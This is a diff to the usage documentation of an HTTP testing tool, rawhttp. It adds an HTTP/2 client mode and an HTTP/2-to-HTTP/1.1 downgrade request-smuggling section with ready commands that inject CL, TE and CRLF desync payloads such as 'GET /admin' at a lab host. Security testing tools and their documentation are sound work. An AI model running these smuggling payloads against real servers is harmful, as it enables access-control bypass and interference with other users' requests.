@@ -12,13 +12,14 @@ A complete, example-driven reference for every mode and flag.
 ## Contents
 
 - [Install & build](#install--build)
-- [The five modes at a glance](#the-five-modes-at-a-glance)
+- [The modes at a glance](#the-modes-at-a-glance)
 - [Global options](#global-options-all-modes)
 - [1. Normal client mode](#1-normal-client-mode)
 - [2. Raw mode](#2-raw-mode)
 - [3. Smuggle mode](#3-smuggle-mode)
 - [4. Fuzz mode](#4-fuzz-mode)
 - [5. Scan mode](#5-scan-mode)
+- [6. HTTP/2 client & downgrade smuggling](#6-http2-client--downgrade-smuggling)
 - [Interactive TUI (`rawhttp -T`)](#interactive-tui-rawhttp--t)
 - [Output formats](#output-formats)
 - [Timeouts](#timeouts)
@@ -55,7 +56,7 @@ make fuzz-replay   # gcc + ASan: replay the seed corpus once (no clang needed)
 
 ---
 
-## The five modes at a glance
+## The modes at a glance
 
 | Mode | Trigger | What it does |
 |------|---------|--------------|
@@ -64,6 +65,8 @@ make fuzz-replay   # gcc + ASan: replay the seed corpus once (no clang needed)
 | **Smuggle** | `--smuggle TECH --target H:P` | Generates and sends a CL.TE / TE.CL / CL.CL / TE.TE desync payload. |
 | **Fuzz** | `--fuzz FILE --target H:P` | Replays a mutation corpus against a template, diffs each result vs a baseline. |
 | **Scan** | `--scan-file FILE` | Fetches many URLs concurrently (pthreads), one result line each. |
+| **HTTP/2** | `--h2 --target H:P` | HTTP/2 client (TLS+ALPN `h2`, or `--h2c` cleartext). Sends one request on stream 1, decodes the response; headers go on the wire verbatim. |
+| **H2 smuggle** | `--h2smuggle TECH --target H:P` | HTTP/2 → HTTP/1.1 downgrade desync: `cl` / `te` / `crlf`. |
 
 The modes are mutually exclusive. Every mode honors the [global options](#global-options-all-modes) below.
 
@@ -293,6 +296,77 @@ rawhttp --scan-file targets.txt --concurrency 8 --output json > results.json
 
 Table columns: `URL  STATUS  LEN  TTFB(ms)  TOTAL(ms)`; failed targets show
 `-` and the error in parentheses.
+
+---
+
+## 6. HTTP/2 client & downgrade smuggling
+
+HTTP/2 is framed and length-prefixed, so a CL/TE confusion cannot live *inside*
+an H2 connection. The desync appears at the seam where an HTTP/2 front-end
+**rewrites** a request into HTTP/1.1 for its back-end: whatever the front-end
+copies across — a `content-length` you supplied, a `transfer-encoding` it
+should have stripped, a CR/LF sitting in a header value — can reframe the
+HTTP/1.1 request the back-end reads. rawhttp hand-rolls just enough HTTP/2
+(connection preface, SETTINGS, HPACK, HEADERS/DATA on stream 1) to send a
+request **without validating it**, which is exactly what a conforming stack
+will not do for you.
+
+### General H2 client
+
+```sh
+# Plain GET over TLS (ALPN negotiates "h2")
+rawhttp --h2 --target example.com:443 --path /
+
+# Custom method, headers and body; --smuggle-host sets :authority
+rawhttp --h2 --target example.com:443 --path /api -X POST \
+        -H 'content-type: application/json' -d '{"x":1}'
+
+# Cleartext h2c prior-knowledge (no TLS, no upgrade dance)
+rawhttp --h2c --h2 --target 127.0.0.1:8080 --path /
+```
+
+Headers from `-H` are HPACK-encoded as literal fields with literal (never
+Huffman) names, verbatim — uppercase names, duplicate headers and embedded
+control bytes all reach the wire unchanged. The response is HPACK-decoded
+(static + dynamic table, Huffman) and printed as `:status`, the header lines,
+then the body; a per-frame trace goes to stderr.
+
+> If the server does not select `h2` in ALPN, rawhttp warns and sends the H2
+> preface anyway (the peer will usually `GOAWAY`). For a known cleartext h2c
+> endpoint use `--h2c`.
+
+### Downgrade smuggling (`--h2smuggle`)
+
+| TECH | Injected | Downgrade effect |
+|------|----------|------------------|
+| `cl` | `content-length: <len-1>` + a DATA body | Back-end reads fewer body bytes than sent; the remainder starts the next request. |
+| `te` | `transfer-encoding: chunked` + a chunked body | Illegal in H2, but a lax front-end forwards it; the back-end switches to chunked framing. |
+| `crlf` | a header value containing `\r\n<smuggled>` | A naive `name: value\r\n` rewrite splits the value onto its own HTTP/1.1 line. |
+
+```sh
+# H2.CL: smuggle a request prefix past a short content-length
+rawhttp --h2smuggle cl --target victim.lab:443 --path / \
+        --smuggled $'GET /admin HTTP/1.1\r\nX-Ignore: x'
+
+# H2.TE: front-end keeps H2 framing, back-end honors chunked
+rawhttp --h2smuggle te --target victim.lab:443 --smuggled 'SMUGGLED'
+
+# H2.CRLF: split the request via a CR/LF in a header value
+rawhttp --h2smuggle crlf --target victim.lab:443 \
+        --smuggled $'GET /admin HTTP/1.1\r\nHost: victim.lab'
+
+# cl advertises body_len-1 by default; override it explicitly
+rawhttp --h2smuggle cl --cl1 0 --target victim.lab:443 --smuggled 'X'
+```
+
+`--path` sets `:path`, `--smuggle-host` sets `:authority`, `--smuggled` is the
+dangling payload (default `SMUGGLED`). Method defaults to `POST` for `cl`/`te`
+(they carry a body) and `GET` for `crlf`. Confirmation is behavioral: watch the
+frame trace and the back-end's response — a `400`, a `RST_STREAM`/`GOAWAY`, or a
+hang (pair with `--timeout` and `--timing`) are the tells that the downgraded
+request reframed.
+
+See [docs/SMUGGLING.md](SMUGGLING.md#http2-downgrade-desync) for the theory.
 
 ---
 
